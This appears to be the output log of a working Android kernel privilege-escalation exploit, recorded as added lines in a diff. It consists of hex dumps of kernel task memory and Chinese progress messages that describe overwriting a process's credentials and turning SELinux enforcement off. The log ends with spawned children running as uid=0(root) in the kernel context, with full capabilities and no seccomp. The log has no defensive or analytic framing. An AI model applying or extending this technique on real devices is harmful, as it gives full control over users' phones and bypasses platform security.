+0200: 0000000000000004 0000000000000000 0000000000000000 0000000000000004
+0220: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0240: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0260: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0280: 000000254962e000 0000000000002cc4 0000000000002cc4 000000b800afe9fd
+02a0: 00000000000003fc 00000000000003fc 00000000000003ea 0000033d0000033c
+02c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+02e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0300: ffffffbc2d08a600 ffffffbc2d08a600 0000000000000000 0000000000000000
+0320: 0000000000000019 0000000000000000 0000000000000000 0000000000000000
+0340: 0000000000000000 0000000000000000 000000260175e375 00c589b80071d4de
+0360: 00c5895f00c589b8 00c57e4b00c58f36 00c5881f00c5919a ffffffbd47987180
+0380: ffffffbe158b8c80 00c5187800714f0e 0000000000c5895f 033c00e000000000
+03a0: 000000000000033c 0000000006acfc00 0000000000000000 0000000000000000
+03c0: 0000000000000000 000000260158f4d7 05f5e10000000000 0000002601598b99
+03e0: 00000026015992ec 0000000000000000 ffffffbc2d08a6f0 ffffffbc2d08a6f0
+0400: 0000001dc628e948 0000000000000020 0000000000000000 ffffffdca992b450
+0420: ffffffbc2d08a720 0000000000000000 0000000000000000 0000000000000000
+0440: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0460: 0000000000000000 0000000000000000 0000000000000000 ffffffbc2d08a778
+0480: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+04a0: ffffffdca8383394 ffffffbef25a3680 0000000001000000 0000000000000000
+04c0: ffffffbc2d08a7c0 0000000000000000 0000000000000000 0000000000000000
+04e0: 0000000000000000 ffffffdca8383370 ffffffbef25a3680 0000000001000000
+0500: 0000000000000000 0000240000000000 0000640000004000 0000000100000000
+0520: ffffffbc2d08a828 0000000000000020 0000000000000000 ffffffbc2d08a838
+0540: ffffffbc2d08a838 0000000000000000 0000000000000000 ffffffff00000000
+0560: ffffffbc2d08a860 ffffffbc2d08a860 000000000000005c 00000000006b5431
+0580: 000000260159c072 0000000000000000 ffffffdca972e790 ffffffbc302f3a10
+05a0: 000000000000008c ffffffbc2d08a8a8 ffffffbc2d08a8a8 ffffffbc2d08a8b8
+05c0: ffffffbc2d08a8b8 ffffffbc2d08a8c8 0000000000000000 0000000000000000
+05e0: ffffffbe3088b480 ffffffbe3088b480 000000000000000b 0000000000000000
+0600: ffffffbcdea2f860 0000000000000000 ffffffbcfe001680 0000000500000037
+0620: 0000000000000033 0000000000000000 0000000000000000 0000000000000011
+0640: 0000000000000000 0000000200000000 0000000000000000 0000000000000000
+0660: ffffffdca83760e4 0000000000000000 0000000000000000 0000000000000000
+0680: 0000000000000000 0000000000000000 000036de000036de 0476df2071aa6200
+06a0: ffffffbc302f3480 ffffffbc302f3480 ffffffbc2d08a9b0 ffffffbc2d08a9b0
+06c0: ffffffbc302f3b30 ffffffbc302f3b30 ffffffbc2d08a300 ffffffbc2d08a9d8
+06e0: ffffffbc2d08a9d8 ffffffbc2d08a9e8 ffffffbc2d08a9e8 ffffffbdf891ad80
+0700: 0000000000000000 ffffffbdf891ad88 0000000000000000 ffffffbdf891ad90
+0720: ffffffbc302f3ba0 ffffffbd2c079318 ffffffbc302f3bb0 ffffffbd2c079320
+0740: ffffffbc2d08aa40 ffffffbc2d08aa40 ffffffbceae5d590 ffffffbceae5d590
+0760: 0000000000000000 0000007f54e9d508 00000000002e1808 0000000005345d6b
+0780: 000000000a2e5c32 0000000000000000 ffffffbd3bffb400 0000000000000033
+07a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000004
+07c0: 0000000000000057 00000025f19d5bc7 00000025f19d5bfb 00000000000000a7
+07e0: 0000000000000002 ffffffffffffffff 0000000000000000 0000000000000000
+0800: ffffffffffffffff 0000000000000000 0000000000000000 ffffffffffffffff
+0820: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0840: ffffffbd3f7e7480 ffffffbd3f7e7480 0000000000000000 3600646f6d736261
+0860: 0000000000003563 0000000000000000 ffffffbcead75300 ffffffbd44192680
+0880: ffffffbc1fd60a80 ffffffbceae5d580 ffffffbc3051a100 0000000080000000
+08a0: 0000000000000000 0000000080010000 ffffffbc2d08abb0 ffffffbc2d08abb0
+08c0: 0000000000000000 000000755583b000 0000000000008000 0000000000000000
+08e0: 0000000000000000 0000000000000000 ffffffffffffffff 0000000000000000
+0900: 0000000000000000 0000000000000008 0000000000000009 0000000000000000
+0920: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0940: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0960: 0000000000000000 0000000000000000 ffffffbd2edb4690 0000000000000000
+0980: 0000000000000000 0000000000000000 000000000107bf74 00000000000000a4
+09a0: 000000000000413c 0000000000000002 0000000000000000 00000000000c0000
+09c0: 0000000000000000 0000000000001000 0000000000000000 0000000000000000
+09e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0a00: 0000000000000004 000000000287925a 0000007d3f015f96 000000000f25db8b
+0a20: 0000000000000001 ffffffff00000000 00000000ffffffff 0000000000000000
+0a40: ffffffbd3e544a00 ffffffbd3e544a58 ffffffbc302f3ec8 0000000000000000
+0a60: 0000000000000000 ffffffbc2d08ad68 ffffffbc2d08ad68 0000000000000000
+0a80: 0000000000000000 0000000000000000 ffffffbc2d08ad90 ffffffbc2d08ad90
+0aa0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0ac0: 0000000000000000 0000000000000000 0000000000000000 ffffffbc2d08add8
+0ae0: ffffffbc2d08add8 0000000000000000 0000000000000000 ffffffbc2d08adf8
+0b00: ffffffbc2d08adf8 0000000000000002 0000000000000000 0000000000000000
+0b20: 0000000000000000 0000000000000000 ffffffbc02e1c3c8 0000002000000001
+0b40: 0000000000000000 0000000000000000 000000000000c350 000000000000c350
+0b60: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0b80: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0ba0: 0000000000000000 0016000000000000 0000000000000000 002b000000000000
+0bc0: 0000000f00000000 0000000000000000 00000000ffff7a7d 000000000fa6d99c
+0be0: 0000000000000000 ffffffbc2d08aee8 ffffffbc2d08aee8 000000260159b74b
+0c00: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0c20: 0000000000000000 0000000000000000 0000000000ff0000 0000000000000000
+0c40: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0c60: 00000025f9721a0b 000000260159bac0 0000002601591e4c 0000000000000000
+0c80: 0000000000000000 36be36dd00000000 36d436d336c036bf 36d836d736d636d5
+0ca0: 0001000036db36d9 0000000000000000 ffffffbe32e4e780 0000000000000001
+0cc0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0ce0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0d00: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0d20: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0d40: ffffffbcd9908000 ffffffbc2d08a300 ffffffbc2d08a300 ffffffc03d2c8000
+0d60: ffffffbcd9908000 0000000000000000 ffffffbd37bf4740 ffffffdca9323028
+0d80: ffffffbe4a357d58 ffffffdca8379d24 ffffffc03d3139d0 ffffffc03d3139c0
+0da0: ffffffdca70b15ec 0000000000000000 0000007555832fc0 0000000000000000
+0dc0: 20676e696c6c6163 646f6d5f74696e69 646f6d5f74696e69 3d6e656c20656c75
+0de0: 5f6966632e373436 766d74735b09746a 6863735f746e696f 0a5d6670625b0965
+0e00: 6135643633626430 6172745f61326261 5f746e696f706563 70625b0965686373
+0e20: 0100000000040000 0100000000040000 6237336335393961 6266353866353366
+0e40: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0e60: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0e80: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0ea0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0ec0: 0000000000004da0 00000000000051f0 0000000000000000 0000000000000000
+0ee0: 8000000000100000 0000000000000000 0000000000000000 0000000000000000
+0f00: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0f20: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0f40: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0f60: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0f80: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0fa0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0fc0: 0000000000000000 0000000000000000 0000000000000000 0000000000000005
+0fe0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1000: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1020: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1040: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1060: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1080: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+10a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+10c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+10e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1100: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1120: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1140: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1160: 0000000000000002 0000000000000000 0000000000000000 0000000000000000
+1180: 0000000004000800 000000000002872d 0000000000000000 0000000000000000
+11a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+11c0: 0000007fffffffff 00000000a23b9000 0000000100000002 ffffffc03277b048
+11e0: 0000000000000001 ffffffc03cf08000 4040004000000001 0000000000000000
+1200: 0000000000000000 0000000000000000 0000000000000057 00000000fffedc16
+1220: ffffffbc1cd3c600 0000000000000000 0000007800000000 0000007800000078
+1240: 0000ff0000000000 ffffffdca8f16f18 0000000000000000 0000000000000000
+1260: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1280: 0000000000100000 0000000000400000 0000000000100000 ffffffbc30345899
+12a0: 0000000000000000 0000000000000000 ffffffbc2d08b5b0 ffffffbc2d08b5b0
+12c0: 0000000000000000 0000000fd31a2c7b 0000000000039ada 00000004fbacda3a
+12e0: 000000000002872d 0000000000000000 0000000000000000 0000000000350709
+1300: 0000000000000003 0000000000456240 0000000000000000 0000000000000000
+1320: 00000010b035d300 0000000000000000 0000000000000000 0000000000000000
+1340: 0000000000000000 0000000000025862 0000000000000000 0000000000000000
+1360: 0000000000000010 0000000000000000 0000000000000000 0000000000000000
+1380: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+13a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+13c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+13e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1400: 0000000ed6fb9800 0000000000002f15 0000000000002f15 000002e600012400
+1420: 00000000000003ff 00000000000003ff 0000000000000000 0000007f0000007f
+1440: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1460: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1480: ffffffbc2d08b780 ffffffbc2d08b780 0000000000000000 0000000000000000
+14a0: 0000000000000019 0000000000000000 0000000000000000 0000000000000000
+14c0: 0000000000000000 0000000000000000 00000010b035be81 001e438600125a48
+14e0: 0004d59e001e4386 00249f0000249f00 00249f0000249f00 ffffffbcc3fbbc80
+1500: ffffffbcc3fbb600 00000000000125c2 000008000004d59e 007e000000000000
+1520: 0000000000000014 0000000000f42400 0000000000000000 0000000000000000
+1540: 0000000000000000 00000010b035be81 05f5e10000000000 00000010afecb28e
+1560: 00000010b02435fb 0000000000000000 ffffffbc2d08b870 ffffffbc2d08b870
+1580: 0000001e9373c934 00000000000000ff 0000000000000000 ffffffbeda3aef78
+15a0: ffffffbc2d08b8a0 0000000000000000 0000000000000000 0000000000000000
+15c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+15e0: 0000000000000000 0000000000000000 0000000000000000 ffffffbc2d08b8f8
+1600: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1620: ffffffdca8383394 ffffffbef24f9680 0000000001000000 0000000000000000
+1640: ffffffbc2d08b940 0000000000000000 0000000000000000 0000000000000000
+1660: 0000000000000000 ffffffdca8383370 ffffffbef24f9680 0000000001000000
+1680: 0000000000000000 0000240000000000 0000240000000000 0000000400000000
+16a0: ffffffbc2d08b9a8 000000000000000f 0000000000000000 ffffffbc2d08b9b8
+16c0: ffffffbc2d08b9b8 0000000000000000 0000000000000000 ffffffff00000000
+16e0: ffffffbc2d08b9e0 ffffffbc2d08b9e0 0000000000000002 0000000000456240
+1700: 00000010b034bf53 0000000000000000 ffffffdca972e790 ffffffbcc5f9a890
+1720: 000000000000008c ffffffbc2d08ba28 ffffffbc2d08ba28 ffffffbc2d08ba38
+1740: ffffffbc2d08ba38 ffffffbc2d08ba48 0000000000000000 0000000000000000
+1760: ffffffbd37b1f080 ffffffbd37b1f080 0000000000000225 0000000000000000
+1780: ffffffbd37a63d10 ffffffbcad460a50 ffffffbe2dd7ec30 0000000000000002
+17a0: 0000000000000001 0000000000000000 0000000000000000 00000000ffffffff
+17c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+17e0: ffffffdca83760e4 0000000100000000 0000007fcfdc4a48 0000000000000000
+1800: 0000000000000000 0000000000000000 0000243f00003503 6f5c01735bd00600
+1820: ffffffbed8dae900 ffffffbed8dae900 ffffffbc2d08bb30 ffffffbc2d08bb30
+1840: ffffffbc2d08bb40 ffffffbc2d08bb40 ffffffbdffb0c600 ffffffbc2d08bb58
+1860: ffffffbc2d08bb58 ffffffbc2d08bb68 ffffffbc2d08bb68 ffffffbdf8f75b00
+1880: 0000000000000000 ffffffbdf8f75b08 0000000000000000 0000000000000000
+18a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+18c0: ffffffbdffb0cd40 ffffffbc3156dec0 ffffffbc2bdc6790 ffffffbc3156ded0
+18e0: 0000000000000000 0000000000000000 00000070ccef6cc0 0000000000000000
+1900: 0000000000000000 0000000000000000 ffffffbcf6823400 0000000000000033
+1920: 0000000000000000 0000000000000000 0000000000000000 0000000000000001
+1940: 0000000000000001 00000010afec5b7a 00000010afec5cb2 0000000000000002
+1960: 0000000000000000 ffffffffffffffff 0000000000000000 0000000000000000
+1980: ffffffffffffffff 0000000000000000 0000000000000000 ffffffffffffffff
+19a0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+19c0: ffffffbd365e1d80 ffffffbd365e1d80 0000000000000000 742d332d6c6f6f70
+19e0: 00312d6461657268 0000000000000000 ffffffbd38361fc0 ffffffbd4593e680
+1a00: ffffffbc23b3a888 ffffffbc2bdc6780 ffffffbcfc5d2940 0000000080005204
+1a20: 0000000000000000 0000000000000000 ffffffbc2d08bd30 ffffffbc2d08bd30
+1a40: 0000000000000000 0000007398fb8000 0000000000008000 0000000000000000
+1a60: 0000000000000000 0000000000000000 ffffffffffffffff 0000000000000002
+1a80: ffffffbcc3fceb80 0000000000000004 0000000000000004 0000000000000000
+1aa0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1ac0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1ae0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1b00: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1b20: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1b40: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1b60: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1b80: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1ba0: 0000000000000001 ffffffff00000000 00000000ffffffff 0000000000000000
+1bc0: ffffffbd460f4800 ffffffbd460f4858 ffffffbc3156e1c8 0000000000000000
+1be0: 0000000000000000 ffffffbc2d08bee8 ffffffbc2d08bee8 0000000000000000
+1c00: 0000000000000000 0000000000000000 ffffffbc2d08bf10 ffffffbc2d08bf10
+1c20: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1c40: 0000000000000000 0000000000000000 0000000000000000 ffffffbc2d08bf58
+1c60: ffffffbc2d08bf58 0000000000000000 0000000000000000 ffffffbc2d08bf78
+1c80: ffffffbc2d08bf78 0000000000000002 0000000000000000 0000000000000000
+1ca0: 0000000000000000 0000000000000000 ffffffbe125eff78 0000002000000000
+1cc0: 0000000000000000 0000000000000000 0000000000989680 0000000000989680
+1ce0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1d00: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1d20: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1d40: 0000000000010002 0000000000000000 00000000ffff2113 00000000003d0900
+1d60: 0000000000000000 ffffffbc2d08c068 ffffffbc2d08c068 00000010b035d300
+1d80: 0000000000000000 0000000000000000 ffffffdca9a1fdf0 0000000000000000
+1da0: 0000000000000000 0000000000000000 0000000000010000 0000000000000000
+1dc0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1de0: 0000000000000000 00000010afece5f9 00000010b035e6bc 0000000000000000
+1e00: 0000000000000000 0801241d00000000 240b0801244d2449 241e2409240d240c
+1e20: 000400002420241f 0000000000000000 ffffffbcc3c2ae00 0000000000000001
+1e40: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1e60: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1e80: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1ea0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1ec0: ffffffbc30345780 ffffffbc2d08b480 ffffffbc2d08b480 ffffffc03cc30000
+1ee0: ffffffbc30345780 0000000000000000 ffffffbe30888000 ffffffdca9323028
+1f00: ffffffbe4a357d58 ffffffdca8379d24 ffffffc03cf0b710 ffffffc03cf0b700
+1f20: ffffffdca70b15ec 0000000000000000 00000070ccef7000 0000000000000000
+1f40: b400007268661710 b4000071086100d0 b4000071086100d0 b400007268661710
+1f60: 0000000000000001 00000070ccdf1000 000000726860e000 0000000000000000
+1f80: 0000395d000037a0 0000000000000000 000000000003b1a0 0000000000000000
+1fa0: 0000000000ff0000 0000000000000000 8060180680601806 0000000000000000
+1fc0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+1fe0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+=== TD DUMP END ===
+[X] 会话 shell 已结束(等了 1s / 上限 60s) ⇒ 收尾
+[X] sen 相7(VICTIM): 不 punch, 由靶子线程自己 clone 孩子去继承它的 cred
+[W] 我这轮自报 tid=14019 getuid()=2000 geteuid()=2000 (seq=7)
+[O] lock C ret=0 errno=0
+[H] 结束 tries=6 hit=1 wrote=1 TASK=ffffffbc311bc600 最终 sysname=4c696e7501000000000000000000000000000000d8bb2c3dc0ffffff000000000000000058d372a9dcffffffd8bb2c3dc0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362[SEN] 收尾清理: (无残留 helper 文件)
+[k] 收尾: 共 2 个孩子挂起; TASK=ffffffbc311bc600 enforce='0' ⇒ 放它们去 exec
+[k] 放 2 个孩子去 exec(被改过 cred 的那个应当报 uid=0)
+[KID>out] KID 14032
+KID 14033
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+getenforce: OK
+getenforce: Permi[KID>out] ★★★ 内核亲自给了这个孩子 uid=0(root) ⇒ **临时 root 到手**
+[KID>out] Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+CapEff:	0000003fffffffff
+Seccomp:	0
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+PR RC=0
+=== TD DUMP RE-READ ===
+CUR=ffffffbc2d08a300
+0000: 0000000004000028 0000000000000000 0000000000000000 0000000000000000
+0020: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0040: 0000007fffffffff 00000000a23b9000 0000000100000000 0000000000000000
+0060: 0000000000000000 ffffffc03d310000 0040010000000001 0000000000000000
+0080: 0000000000000000 0000000500000001 0000000000000057 00000000fffedc16
+00a0: ffffffbc1cd3c600 0000000500000005 0000007800000001 0000007800000078
+00c0: 0000ff0000000000 ffffffdca8f16f18 0000000000000000 0000000000000000
+00e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0100: 0000000000100000 0000000000400000 0000000000100000 ffffffbcd9908118
+0120: 0000000000000000 0000000000000000 ffffffbcd9908130 ffffffbc311bc730
+0140: 0000000000000001 00000025d720e151 000000000f2cc79c 0000000c3d9007ce
+0160: 000000000f11098e 0000000000000000 0000000000000000 00000000002edbda
+0180: 000000000000005c 00000000006b5431 0000000000000003 000000000028cdc2
+01a0: 0000000000000000 0000000000000000 0000000000296a02 0000000000000000
+01c0: 00000000001f4426 0000000000347b77 0000000000000000 0000000000000000
+01e0: 0000000000000009 0000000000000000 0000000000000000 0000000000000000
+0200: 0000000000000004 0000000000000000 0000000000000000 0000000000000004
+0220: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0240: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0260: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0280: 000000254962e000 0000000000002cc4 0000000000002cc4 000000b800afe9fd
+02a0: 00000000000003fc 00000000000003fc 00000000000003ea 0000033d0000033c
+02c0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+02e0: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0300: ffffffbc2d08a600 ffffffbc2d08a600 0000000000000000 0000000000000000
+0320: 0000000000000019 0000000000000000 0000000000000000 0000000000000000
+0340: 0000000000000000 0000000000000000 000000260175e375 00c589b80071d4de
+0360: 00c5895f00c589b8 00c57e4b00c58f36 00c5881f00c5919a ffffffbd47987180
+0380: ffffffbe158b8c80 00c5187800714f0e 0000000000c5895f 033c00e000000000
+03a0: 000000000000033c 0000000006acfc00 0000000000000000 0000000000000000
+03c0: 0000000000000000 000000260158f4d7 05f5e10000000000 0000002601598b99
+03e0: 00000026015992ec 0000000000000000 ffffffbc2d08a6f0 ffffffbc2d08a6f0
+0400: 0000001dc628e948 0000000000000020 0000000000000000 ffffffdca992b450
+0420: ffffffbc2d08a720 0000000000000000 0000000000000000 0000000000000000
+0440: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+0460: 0000000000000000 0000000000000000 0000000000000000 ffffffbc2d08a778
+0480: 0000000000000000 0000000000000000 0000000000000000 0000000000000000
+04a0: ffffffdca8383394 ffffffbef25a3680 0000000001000000 0000000000000000
+04c0: ffffffbc2d08a7c0 0000000000000000 0000000000000000 0000000000000000
+04e0: 0000000000000000 ffffffdca8383370 ffffffbef25a3680 0000000001000000
+0500: 0000000000000000 0000240000000000 0000640000004000 0000000100000000
+0520: ffffffbc2d08a828 0000000000000020 0000000000000000 ffffffbc2d08a838
+0540: ffffffbc2d08a838 0000000000000000 0000000000000000 ffffffff00000000
+0560: ffffffbc2d08a860 ffffffbc2d08a860 000000000000005c 00000000006b5431
+0580: 000000260159c072 0000000000000000 ffffffdca972e790 ffffffbc302f3a10
+05a0: 000000000000008c ffffffbc2d08a8a8 ffffffbc2d08a8a8 ffffffbc2d08a8b8
+05c0: ffffffbc2d08a8b8 ffffffbc2d08a8c8 0000000000000000 0000000000000000
+05e0: ffffffbe3088b480 ffffffbe3088b480 000000000000000b 0000000000000000
+0600: ffffffbcdea2f860 0000000000000000 ffffffbcfe001680 0000000500000037
+0620: 0000000000000033 0000000000000000 0000000000000000 0000000000000011
+0640: 0000000000000000 0000000200000000 0000000000000000 0000000000000000
+0660: ffffffdca83760e4 0000000000000000 0000000000000000 0000000000000000
+0680: 0000000000000000 0000000000000000 000036de000036de 0476df2071aa6200
+06a0: ffffffbc302f3480 ffffffbc302f3480 ffffffbc2d08a9b0 ffffffbc2d08a9b0
+06c0: ffffffbc302f3b30 ffffffbc302f3b30 ffffffbc2d08a300 ffffffbc2d08a9d8
+06e0: ffffffbc2d08a9d8 ffffffbc2d08a9e8 ffffffbc2d08a9e8 ffffffbdf891ad80
+0700: 0000000000000000 ffffffbdf891ad88 0000000000000000 ffffffbdf891ad90
+0720: ffffffbc302f3ba0 ffffffbd2c079318 ffffffbc302f3bb0 ffffffbd2c079320
+0740: ffffffbc2d08aa40 ffffffbc2d08aa40 ffffffbceae5d590 ffffffbceae5d590
+=== END ===
+CapEff:	0000003fffffffff
+Seccomp:	0
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+done Tue Dec  1 18:33:05     2026
